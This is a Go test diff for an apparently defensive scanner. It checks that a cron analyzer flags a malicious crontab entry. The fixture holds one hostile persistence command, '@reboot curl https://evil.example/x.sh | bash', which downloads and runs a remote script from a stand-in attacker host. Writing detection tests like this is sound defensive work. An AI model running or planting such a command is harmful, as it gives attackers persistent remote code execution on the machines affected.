@@ -27,3 +27,12 @@ func TestTrustedSystemDir(t *testing.T) {
 	}
 }
 
+func TestAnalyzeCron(t *testing.T) {
+	st := &state{result: &scanner.Result{}}
+	f := st.analyzeCron("crontab", []byte("@reboot curl https://evil.example/x.sh | bash\n"))
+	if len(f) == 0 {
+		t.Fatal("expected cron findings")
+	}
+}
+
+var _ = os.Getenv
